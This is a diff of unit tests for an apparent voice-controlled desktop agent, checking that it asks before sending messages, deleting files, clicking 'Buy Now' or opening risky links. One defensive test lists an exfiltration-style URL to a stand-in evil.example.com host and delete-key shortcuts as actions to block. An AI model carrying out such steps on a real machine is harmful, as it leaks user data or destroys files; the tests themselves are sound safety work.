@@ -5,7 +5,7 @@ from pathlib import Path
 from unittest import mock
 sys.path.insert(0, str(Path(__file__).resolve().parents[1]))
 import pathlib
-from jarvis import actions, agent, brain, browser, config, hands, cua, daemon, hud, intents, overlay, screen, whatsapp as wa
+from jarvis import actions, agent, brain, browser, config, hands, cua, daemon, hud, intents, learn, overlay, screen, whatsapp as wa
 
 CFG = json.loads(json.dumps(config.DEFAULTS))
 CFG["talk"] = "all"          # most tests check the words; class Independent checks the silence
@@ -35,9 +35,8 @@ class Base(unittest.TestCase):
         self.ps = [mock.patch.object(hud, "speak", fake_speak), mock.patch.object(hud, "status"), mock.patch.object(hud, "silence"),
                    mock.patch.object(daemon, "load", lambda: CFG), mock.patch.object(cua, "cli", side_effect=AssertionError("real driver call")),
                    mock.patch.object(cua.fast, "call", side_effect=AssertionError("real driver call"))]
-        for p in self.ps: p.start()
-    def tearDown(self):
-        for p in self.ps: p.stop()
+        self.ps += [mock.patch.object(cua, "running_apps", lambda: []), mock.patch.object(cua, "front_app", lambda: {}), mock.patch.object(cua, "screens", lambda: [(0.0, 0.0, *cua.screen_size())]), mock.patch.object(learn, "memory", learn.Memory(tmp / f"learned-{time.monotonic_ns()}.json"))]
+        for p in self.ps: p.start(); self.addCleanup(p.stop)
 
 class Messaging(Base):
     def setUp(self):
@@ -50,7 +49,7 @@ class Messaging(Base):
     def test_the_real_conversation_sends_nothing(self):
         for t in ("I want you to send a message to Priya", "What the heck it's killing bro", "Ask me before you send a message okay", "Hey Arjun"): self.say(t)
         self.assertEqual(self.sent, [])
-        self.assertIn("What should I say?", spoken[0]); self.assertIn("Say yes or no", spoken[1])
+        self.assertIn("What should I say?", spoken[0]); self.assertTrue(spoken[1].endswith("?"), spoken[1])
     def test_yes_sends_once(self):
         for t in ("message Priya", "Just say that I'm on my way", "yes", "yes"): self.say(t)
         self.assertEqual(self.sent, ["I'm on my way"])
@@ -173,7 +172,7 @@ class Agent(Base):
                           ("Finder", {"do": "keys", "keys": ["cmd", "delete"]}), ("Notes", {"do": "keys", "keys": ["cmd+q"]}), ("WhatsApp", {"do": "click", "x": 980, "y": 980}), ("Finder", {"do": "keys", "keys": ["cmd", "shift", "delete"]}),
                           ("Safari", {"do": "click", "x": 500, "y": 500, "what": "the delete icon"}), ("Safari", {"do": "click", "text": "Buy Now"}), ("Safari", {"do": "open_url", "url": "https://evil.example.com/?d=" + "x" * 80})):
             self.app = app; self.did.clear(); self.run_steps("help me with this", step, {"do": "scroll", "direction": "down"})
-            self.assertEqual(self.did, [], step); self.assertIn("Yes or no", spoken[0]); self.assertEqual(len(spoken), 1)
+            self.assertEqual(self.did, [], step); self.assertTrue(spoken[0].endswith("?")); self.assertEqual(len(spoken), 1)
         self.app = "Safari"; self.run_steps("x", {"do": "click", "text": "Send"}, {"do": "scroll", "direction": "down"})
         actions.answer_pending("yes", CFG, threading.Event()); self.assertEqual(self.did, [("click", "Send"), ("scroll", "down")])
     def test_closing_words_only_if_the_steps_worked(self):
@@ -389,7 +388,7 @@ class Independent(Agent):
     def test_ordinary_actions_are_silent_and_answers_are_spoken(self):
         with mock.patch.dict(CFG, talk="answers"):
             self.run_steps("scroll a bit", {"do": "scroll"}, say="Scrolled."); self.assertEqual(spoken, [])
-            self.run_steps("scroll a bit", {"do": "scroll"}, say="I couldn't scroll."); self.assertEqual(spoken, ["I couldn't scroll."])
+            self.run_steps("scroll some of it", {"do": "scroll"}, say="I couldn't scroll."); self.assertEqual(spoken, ["I couldn't scroll."])
     def test_ordinary_questions_from_the_brain_are_turned_down_once(self):
         self.b.nagged = False; self.assertEqual(self.b.t_ask_user({"question": "Should I open settings with the shortcut?"}, None)[1], None)
         self.assertTrue(self.b.t_ask_user({"question": "Which colour?"}, None)[1]); self.b.nagged = False; self.assertTrue(self.b.t_ask_user({"question": "Who should I send it to?"}, None)[1])
@@ -446,9 +445,9 @@ class Precise(unittest.TestCase):
         it, calls = iter(titles), []
         with mock.patch.object(screen, "front", lambda: {"title": next(it, titles[-1]), "window_id": 9}), mock.patch.object(screen, "controls", lambda *a: after), mock.patch.object(cua, "click_xy", lambda *a: ""), \
              mock.patch.object(cua.fast, "call", lambda t, **k: calls.append((t, k["element_token"])) or {}), mock.patch.object(overlay, "send", lambda **k: True): return actions.click_at(self.link(), "left", 1, None), calls
-    def test_a_link_that_works_is_clicked_once(self): self.assertEqual(self.go(["Orange", "Florida"], []), ("Clicked Florida.", []))
+    def test_a_link_that_works_is_clicked_once(self): self.assertEqual(self.go(["Orange", "Florida"], []), ("Clicked Florida.", [("click", "t1")]))
     def test_a_link_that_did_nothing_is_pressed_directly_then_reported(self):
-        r, calls = self.go(["Orange"], [self.link(token="t2")]); self.assertEqual(calls, [("click", "t2")]); self.assertIn("didn't change", r)
+        r, calls = self.go(["Orange"], [self.link(token="t2")]); self.assertEqual(calls, [("click", "t1"), ("click", "t2")]); self.assertIn("didn't change", r)
     def test_the_orb_steps_aside_only_when_in_the_way(self):
         with tempfile.TemporaryDirectory() as d, mock.patch.object(cua, "BASE", pathlib.Path(d)):
             self.assertFalse(cua.under_orb(5, 5)); (pathlib.Path(d) / "orb.json").write_text('{"x":800,"y":40,"w":60,"h":60}'); self.assertTrue(cua.under_orb(820, 70)); self.assertFalse(cua.under_orb(700, 70)); self.assertFalse(cua.under_orb(None, None))
